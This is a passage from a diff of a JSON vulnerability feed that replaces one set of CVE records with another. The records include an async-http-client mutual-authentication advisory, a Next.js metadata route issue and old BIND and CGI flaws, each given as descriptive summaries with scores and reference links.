-        "https://github.com/AsyncHttpClient/async-http-client/security/advisories/GHSA-7grg-jcf7-rpmx",
-        "https://github.com/AsyncHttpClient/async-http-client/commit/5ee2841cbf268bba4a200578be3938ccfc6cc6d6",
-        "https://github.com/AsyncHttpClient/async-http-client/commit/663a1a91757904b22cfe37e2e6049f1f8ea6ae59",
-        "https://github.com/AsyncHttpClient/async-http-client/commit/e1871a19972fb496be1b8ac6be11d79e22ff2162",
-        "https://github.com/AsyncHttpClient/async-http-client/commit/e9f2f7423e0f6503f529656f2955a1317e56ba14"
-      ],
-      "vulnerableProducts": [
-        "org.asynchttpclient:async-http-client maven"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-85716",
-      "summary": "### Impact\nFor SCRAM, and for Digest with mutual authentication, the client computes the server's verification value (the SCRAM ServerSignature, or the Digest rspauth) but does not act on the result. If the value is present and does not verify, the client only logs it and still delivers the response to the application as a successful, authenticated result. A server that never proved knowledge of the shared secret is accepted, so the client loses its ability to detect an impostor. Over TLS the real server always returns a valid value and the issue is inert; it matters over a non TLS transport, or when the transport is already compromised, where it removes the client's only signal that the peer does not know the secret.\n\n### Affected versions\n* 3.x: 3.0.8 through 3.0.11\n\nEarlier 3.0.x releases are not affected: neither SCRAM nor the Digest Authentication-Info handling existed before 3.0.8. The 2.x line is not affected either: it has no SCRAM support, and its interceptor chain does not implement Digest mutual authentication, so there is no verification result to act on.\n\n### Patches\nFixed in 3.0.12. A present ServerSignature (SCRAM) or rspauth (Digest) that does not verify now fails the request instead of being logged and ignored, on both the origin and proxy paths.\n\n### Known limitations\nVerification is only enforced when the value is present and the parameters the client sent can be recovered. A response that omits the Authentication-Info header entirely, or that carries the header without a recognisable verification parameter, is still accepted: a well behaved server may send the value in chunked trailers, which the client does not read. An impostor that simply omits the value is therefore still accepted. The two schemes differ on malformed input: SCRAM aborts when the data parameter is present but is not valid base64, whereas Digest treats an unparseable rspauth (an unterminated quote, an empty unquoted value, or a bare rspauth token) as absent and accepts the response. Enforcing presence is tracked as a follow up.\n\nVerification is also skipped when the parameters the client sent cannot be recovered from its own Authorization header, in which case the exchange is delivered rather than failed.\n\n### Details\nIn the auth interceptor, processScramAuthenticationInfo and processAuthenticationInfo computed the verification value and compared it, but did not stop the response from being delivered. Both now abort the exchange when the value is present and does not verify. The Digest expected value must be computed over the parameters actually sent on the wire, which the client recovers from its own Authorization header, because the realm carried on the response future is rebuilt for header emission and does not hold the values that were sent.\n\nNote that 3.0.12 is itself affected by a separate issue, GHSA-rqf5-2wxv-rjf4, where a Digest challenge the client cannot read downgrades to Basic and sends the password in cleartext. Upgrade to 3.0.13 to pick up both fixes.\n\n### Known limitation\n\nThis fix does not cover Digest exchanges negotiated with `qop=\"auth-int\"`. Under auth-int the rspauth signs the response entity-body, which has not been read when the header is processed, so the expected value cannot be derived at that point. The client logs a warning and delivers the response without enforcing mutual authentication.\n\nA peer that controls the challenge can select this deliberately by offering `qop=\"auth-int\"` alone, which switches mutual authentication off for the whole exchange. Offering `auth,auth-int` does not work, because the client prefers auth. Verification under auth-int needs to be deferred until the body has been read, which is tracked separately as GHSA-qhv6-3pmh-95q4.",
-      "cvssScore": 3.7,
-      "severity": "Low",
-      "published": "2026-09-17",
-      "modified": "2026-09-17",
-      "cwe": {
-        "cwe_id": "CWE-287",
-        "name": "Improper Authentication"
-      },
-      "references": [
-        "https://github.com/AsyncHttpClient/async-http-client/security/advisories/GHSA-fj9w-c36g-h5x8",
-        "https://github.com/AsyncHttpClient/async-http-client/pull/2235",
-        "https://github.com/AsyncHttpClient/async-http-client/commit/10b3db9910f0bbad2ea3dc7c7553bae12bc4a5e4",
-        "https://github.com/AsyncHttpClient/async-http-client/commit/685173afea07892462071d966ef6ce5c88cbc66f",
-        "https://github.com/AsyncHttpClient/async-http-client/commit/7fe8700fd5b46c668cee7774624f36b87b9dd32a"
-      ],
-      "vulnerableProducts": [
-        "org.asynchttpclient:async-http-client maven"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-9161",
-      "summary": "Observable response discrepancy vulnerability in DernekPlus Website Template allows Account Footprinting.\n\nThis issue affects Website Template: through 10092026. NOTE: The vendor was contacted early about this disclosure but did not respond in any way.",
+      "id": "CVE-2026-94485",
+      "summary": "In Next.js App Router applications built with webpack, metadata image routes such as opengraph-image and twitter-image ignore the `dynamicParams` route segment option. An attacker can request metadata image URLs for dynamic segments that were deliberately excluded from `generateStaticParams()`.",
       "cvssScore": 5.3,
       "severity": "Medium",
-      "published": "2026-09-10",
-      "modified": "2026-09-10",
-      "cwe": null,
+      "published": "2026-10-07",
+      "modified": "2026-10-07",
+      "cwe": {
+        "cwe_id": "CWE-346",
+        "name": "Origin Validation Error"
+      },
       "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-9161",
-        "https://siberguvenlik.gov.tr/guvenlik-bildirimleri/detay/tr-26-1062"
+        "https://github.com/vercel/next.js/security/advisories/GHSA-f87g-xv8r-7p7x",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-94485",
+        "https://github.com/vercel/next.js/commit/2d9f50a409312696145b82b3157aadb6b1fef476",
+        "https://github.com/vercel/next.js/releases/tag/v16.3.8",
+        "https://github.com/advisories/GHSA-f87g-xv8r-7p7x"
       ],
-      "vulnerableProducts": [],
+      "vulnerableProducts": [
+        "next npm"
+      ],
       "isExploited": false
     },
     {
-      "id": "CVE-2000-1130",
-      "summary": "McAfee WebShield SMTP 4.5 allows remote attackers to bypass email content filtering rules by including Extended ASCII characters in name of the attachment.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2001-01-09",
+      "id": "CVE-1999-0837",
+      "summary": "Denial of service in BIND by improperly closing TCP sessions via so_linger.",
+      "cvssScore": 10,
+      "severity": "Critical",
+      "published": "1999-11-10",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2000-11/0324.html",
-        "http://www.securityfocus.com/bid/1993",
-        "http://archives.neohapsis.com/archives/bugtraq/2000-11/0324.html",
-        "http://www.securityfocus.com/bid/1993"
+        "ftp://ftp.caldera.com/pub/security/OpenLinux/CSSA-1999-034.1.txt",
+        "http://sunsolve.sun.com/pub-cgi/retrieve.pl?doctype=coll&doc=secbull/194",
+        "http://www.securityfocus.com/bid/788",
+        "ftp://ftp.caldera.com/pub/security/OpenLinux/CSSA-1999-034.1.txt",
+        "http://sunsolve.sun.com/pub-cgi/retrieve.pl?doctype=coll&doc=secbull/194"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2000-1131",
-      "summary": "Bill Kendrick web site guestbook (GBook) allows remote attackers to execute arbitrary commands via shell metacharacters in the _MAILTO form variable.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2001-01-09",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2000-11/0144.html",
-        "http://www.securityfocus.com/bid/1940",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5509",
-        "http://archives.neohapsis.com/archives/bugtraq/2000-11/0144.html",
-        "http://www.securityfocus.com/bid/1940"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2000-1132",
-      "summary": "DCForum cgforum.cgi CGI script allows remote attackers to read arbitrary files, and delete the program itself, via a malformed \"forum\" variable.",
-      "cvssScore": 6.4,
+      "id": "CVE-1999-0848",
+      "summary": "Denial of service in BIND named via consuming more than \"fdmax\" file descriptors.",
+      "cvssScore": 5,
       "severity": "Medium",
-      "published": "2001-01-09",
+      "published": "1999-11-10",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2000-11/0218.html",
-        "http://www.dcscripts.com/dcforum/dcfNews/124.html#1",
-        "http://www.osvdb.org/1646",
-        "http://www.securityfocus.com/bid/1951",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5533"
+        "ftp://ftp.caldera.com/pub/security/OpenLinux/CSSA-1999-034.1.txt",
+        "http://sunsolve.sun.com/pub-cgi/retrieve.pl?doctype=coll&doc=secbull/194",
+        "http://www.securityfocus.com/bid/788",
+        "ftp://ftp.caldera.com/pub/security/OpenLinux/CSSA-1999-034.1.txt",
+        "http://sunsolve.sun.com/pub-cgi/retrieve.pl?doctype=coll&doc=secbull/194"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0193",
+      "summary": "Denial of service in Ascend and 3com routers, which can be rebooted by sending a zero length TCP option.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "1997-12-01",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0193",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0193"
       ],
       "vulnerableProducts": [],
       "isExploited": false
